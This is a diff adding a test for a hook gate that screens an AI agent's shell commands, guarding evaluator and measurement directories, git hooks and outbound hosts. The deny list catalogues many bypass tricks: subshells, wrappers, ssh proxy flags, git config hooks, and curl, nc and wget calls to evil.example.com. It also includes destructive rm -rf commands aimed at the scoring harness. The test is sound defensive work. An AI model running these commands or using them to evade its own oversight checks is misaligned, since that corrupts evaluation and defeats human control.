@@ -1425,4 +1425,239 @@ describe('Compiled Python hook gate subprocess verification (python -I -S)', () 
       });
     }
   });
+
+  it('blocks Wave 5.2 shell-grammar, ancestor, git-config, indirect-host, write-form, wrapper, and net-tool bypasses while allowing read-only source copies', () => {
+    const dir = createTempDir();
+    const base = createSampleSpec();
+    const spec: HookSpec = {
+      ...base,
+      defaultTier: 'agent',
+      protectedPaths: [
+        ...(base.protectedPaths ?? []),
+        {
+          ruleId: 'wall.protected.evaluator_dir',
+          category: 'evaluator',
+          glob: 'benchmarks/evaluator/**',
+          isWall: true,
+          rationale: 'Evaluator directory cannot be modified by an agent.',
+          hint: 'Report evaluator defects via /v1/signals instead of modifying benchmarks/evaluator/**.',
+        },
+      ],
+      hosts: {
+        trustedHosts: ['api.github.com', 'github.com', 'allowed.example.com'],
+        aiModelHosts: [],
+        blockedHosts: ['evil.example.com', '169.254.169.254'],
+        unknownHostTier: 'deny',
+      },
+    };
+    const compiled = compileHookGate(spec);
+    const written = writeCompiledHookGate(compiled, {
+      outDir: dir,
+      precompileBytecode: true,
+      pythonExecutable: PYTHON_BIN,
+    });
+    const gate = written.bytecodePath!;
+
+    const denyCases: Array<[string, string, string]> = [
+      // 1. Shell grouping & control-flow keywords
+      ['T234-1 subshell rm', '( rm -rf evals/harness )', 'wall.protected.measurement'],
+      ['T234-1 brace group cp', '{ cp x evals/harness/; }', 'wall.protected.measurement'],
+      ['T234-1 if/then rm', 'if true; then rm -rf evals/harness; fi', 'wall.protected.measurement'],
+      [
+        'T234-1 for/do cp',
+        'for f in x; do cp $f evals/harness/; done',
+        'wall.protected.measurement',
+      ],
+      [
+        'T234-1 while/do cp',
+        'while true; do cp x evals/harness/; done',
+        'wall.protected.measurement',
+      ],
+      ['T234-1 subshell git hooks', '(cp x .git/hooks/pre-commit)', 'wall.git_hooks_and_config'],
+      [
+        'T234-1 subshell git restore',
+        '(git restore evals/harness/scorer.py)',
+        'wall.protected.measurement',
+      ],
+      ['T234-1 subshell curl', '( curl evil.example.com )', 'wall.host.blocked'],
+      ['T234-1 if/then curl', 'if true; then curl evil.example.com; fi', 'wall.host.blocked'],
+      ['T234-1 brace group nc', '{ nc evil.example.com 443; }', 'wall.host.blocked'],
+      // 2. Deleting or moving an ancestor of a protected folder / .git / .
+      ['T234-2 rm -rf evals', 'rm -rf evals', 'wall.protected.measurement'],
+      ['T234-2 rm -rf ./evals', 'rm -rf ./evals', 'wall.protected.measurement'],
+      ['T234-2 rm -rf evals/harness/..', 'rm -rf evals/harness/..', 'wall.protected.measurement'],
+      ['T234-2 mv evals evals_old', 'mv evals evals_old', 'wall.protected.measurement'],
+      ['T234-2 rm -rf .git', 'rm -rf .git', 'wall.git_hooks_and_config'],
+      ['T234-2 rm -rf .', 'rm -rf .', 'wall.protected.measurement'],
+      [
+        'T234-2 git checkout ancestor',
+        'git checkout HEAD~1 -- evals',
+        'wall.protected.measurement',
+      ],
+      ['T234-2 git restore .', 'git restore -s X .', 'wall.protected.measurement'],
+      // 3. git config & git -c dangerous keys
+      [
+        'T234-3 git config hooksPath',
+        'git config core.hooksPath /tmp/h',
+        'wall.git_hooks_and_config',
+      ],
+      [
+        'T234-3 git config --local hooksPath',
+        'git config --local core.hooksPath /tmp/h',
+        'wall.git_hooks_and_config',
+      ],
+      [
+        'T234-3 git -c hooksPath',
+        'git -c core.hooksPath=/tmp/h commit',
+        'wall.git_hooks_and_config',
+      ],
+      ['T234-3 git config alias', "git config alias.st '!sh evil.sh'", 'wall.git_hooks_and_config'],
+      // 4. Indirect ssh / scp / rsync / git host flags
+      [
+        'T234-4 ssh -o ProxyJump',
+        'ssh -o ProxyJump=evil.example.com github.com',
+        'wall.host.blocked',
+      ],
+      [
+        'T234-4 ssh -oProxyCommand',
+        "ssh -oProxyCommand='nc evil.example.com 22' github.com",
+        'wall.host.blocked',
+      ],
+      ['T234-4 ssh -W', 'ssh -W evil.example.com:443 github.com', 'wall.host.blocked'],
+      ['T234-4 ssh -L', 'ssh -L 8080:evil.example.com:443 github.com', 'wall.host.blocked'],
+      ['T234-4 ssh -R', 'ssh -R 8080:evil.example.com:443 github.com', 'wall.host.blocked'],
+      [
+        'T234-4 scp -o ProxyCommand',
+        "scp -o ProxyCommand='nc evil.example.com 22' file github.com:/tmp/",
+        'wall.host.blocked',
+      ],
+      ['T234-4 rsync -e ssh -J', "rsync -e 'ssh -J evil.example.com' a b", 'wall.host.blocked'],
+      [
+        'T234-4 git -c core.sshCommand',
+        "git -c core.sshCommand='ssh evil.example.com' fetch",
+        'wall.git_hooks_and_config',
+      ],
+      [
+        'T234-4 GIT_SSH_COMMAND',
+        "GIT_SSH_COMMAND='ssh evil.example.com' git fetch",
+        'wall.host.blocked',
+      ],
+      [
+        'T234-4 git fetch --upload-pack',
+        "git fetch --upload-pack='nc evil.example.com 443' origin",
+        'wall.host.blocked',
+      ],
+      // 5. Missing write forms (find -delete/-exec, >|, git stash push)
+      ['T234-5 find harness -delete', 'find evals/harness -delete', 'wall.protected.measurement'],
+      ['T234-5 find ancestor -delete', 'find evals -delete', 'wall.protected.measurement'],
+      ['T234-5 find -exec rm', 'find evals/harness -exec rm -f {} +', 'wall.protected.measurement'],
+      [
+        'T234-5 clobber redirect >|',
+        'echo x >| evals/harness/scorer.py',
+        'wall.protected.measurement',
+      ],
+      ['T234-5 git stash push dir', 'git stash push evals/harness', 'wall.protected.measurement'],
+      [
+        'T234-5 git stash push -- file',
+        'git stash push -- evals/harness/scorer.py',
+        'wall.protected.measurement',
+      ],
+      // 6. Missing wrappers
+      ['T234-6 watch curl', 'watch -n 1 curl evil.example.com', 'wall.host.blocked'],
+      ['T234-6 strace curl', 'strace -f curl evil.example.com', 'wall.host.blocked'],
+      ['T234-6 ltrace curl', 'ltrace -f curl evil.example.com', 'wall.host.blocked'],
+      ['T234-6 chrt curl', 'chrt -f 50 curl evil.example.com', 'wall.host.blocked'],
+      ['T234-6 taskset curl', 'taskset -c 0 curl evil.example.com', 'wall.host.blocked'],
+      ['T234-6 unshare curl', 'unshare -n curl evil.example.com', 'wall.host.blocked'],
+      ['T234-6 flock rm', 'flock /tmp/l rm -rf evals/harness', 'wall.protected.measurement'],
+      ['T234-6 busybox rm', 'busybox rm -rf evals/harness', 'wall.protected.measurement'],
+      ['T234-6 busybox wget', 'busybox wget evil.example.com', 'wall.host.blocked'],
+      ['T234-6 xargs rm', 'xargs -I{} rm -rf evals/harness', 'wall.protected.measurement'],
+      ['T234-6 parallel curl', 'parallel -j 2 curl evil.example.com', 'wall.host.blocked'],
+      // 7. Additional network tools & env prefixes
+      ['T234-7 ping blocked', 'ping -c 1 evil.example.com', 'wall.host.blocked'],
+      ['T234-7 traceroute blocked', 'traceroute evil.example.com', 'wall.host.blocked'],
+      ['T234-7 tracepath blocked', 'tracepath evil.example.com', 'wall.host.blocked'],
+      ['T234-7 whois blocked', 'whois evil.example.com', 'wall.host.blocked'],
+      ['T234-7 nmap blocked', 'nmap -p 443 evil.example.com', 'wall.host.blocked'],
+      ['T234-7 ssh-keyscan blocked', 'ssh-keyscan evil.example.com', 'wall.host.blocked'],
+      ['T234-7 httpie blocked', 'http GET evil.example.com/api', 'wall.host.blocked'],
+      ['T234-7 httpsie blocked', 'https evil.example.com/api', 'wall.host.blocked'],
+      ['T234-7 perl IO::Socket', "perl -MIO::Socket -e 'IO::Socket::INET->new()'", 'host.unknown'],
+      ['T234-7 ruby net/http', 'ruby -e "require \'net/http\'; Net::HTTP.get(u)"', 'host.unknown'],
+      [
+        'T234-7 python heredoc socket',
+        'python3 <<EOF\nimport socket\ns = socket.socket()\nEOF',
+        'host.unknown',
+      ],
+      [
+        'T234-7 docker run curl',
+        'docker run --rm alpine curl evil.example.com',
+        'wall.host.blocked',
+      ],
+      ['T234-7 docker run --network', 'docker run --network host alpine sh', 'host.unknown'],
+      [
+        'T234-7 ALL_PROXY socks5',
+        'ALL_PROXY=socks5://evil.example.com:1080 curl https://allowed.example.com',
+        'wall.host.blocked',
+      ],
+      // 8. Destination writes & mv source MUST STILL DENY
+      [
+        'T234-8 mv protected source',
+        'mv evals/harness/scorer.py /tmp/x',
+        'wall.protected.measurement',
+      ],
+      [
+        'T234-8 tar -cf protected dest',
+        'tar -cf evals/harness/out.tar x',
+        'wall.protected.measurement',
+      ],
+    ];
+
+    for (const [label, command, expectedRule] of denyCases) {
+      const res = runGate(
+        gate,
+        JSON.stringify({ lifecycle_hook: 'PreTool', tool: 'Bash', command, cwd: dir }),
+      );
+      expect(res.status, label).toBe(0);
+      expect(res.verdict, label).toMatchObject({
+        decision: 'deny',
+        allow: false,
+        rule_id: expectedRule,
+      });
+    }
+
+    // Read-only source copies (Item 8) and benign commands MUST ALLOW (zero false positives).
+    const allowCases: Array<[string, string]> = [
+      ['T234-8 cp protected source to /tmp', 'cp evals/harness/scorer.py /tmp/x'],
+      ['T234-8 tar -czf /tmp reading protected', 'tar -czf /tmp/out.tgz evals/harness'],
+      ['T234-8 rsync protected source to /tmp', 'rsync -a evals/harness/ /tmp/backup/'],
+      ['T234-8 ln -s protected target to /tmp', 'ln -s evals/harness/scorer.py /tmp/link'],
+      ['T234-2 ls ancestor', 'ls evals'],
+      ['T234-2 cat file in ancestor', 'cat evals/README.md'],
+      ['T234-2 rm sibling dir under evals', 'rm -rf evals/other_dir'],
+      ['T234-2 mv unrelated dir', 'mv tmp_dir tmp_dir2'],
+      ['T234-3 git config --get', 'git config --get user.name'],
+      ['T234-3 git config --list', 'git config --list'],
+      ['T234-3 git config --show-origin', 'git config --show-origin user.email'],
+      ['T234-5 find read-only', "find evals -name '*.py'"],
+      ['T234-5 git stash list', 'git stash list'],
+      ['T234-7 perl non-network', "perl -e 'print 1'"],
+      ['T234-7 ruby non-network', "ruby -e 'puts 1'"],
+      ['T234-7 python heredoc non-network', 'python3 <<EOF\nprint(1 + 1)\nEOF'],
+      ['T234-7 docker run --network none', 'docker run --network none alpine echo hi'],
+    ];
+
+    for (const [label, command] of allowCases) {
+      const res = runGate(
+        gate,
+        JSON.stringify({ lifecycle_hook: 'PreTool', tool: 'Bash', command, cwd: dir }),
+      );
+      expect(res.status, label).toBe(0);
+      expect(res.verdict, label).toMatchObject({
+        decision: 'allow',
+        allow: true,
+      });
+    }
+  });
 });
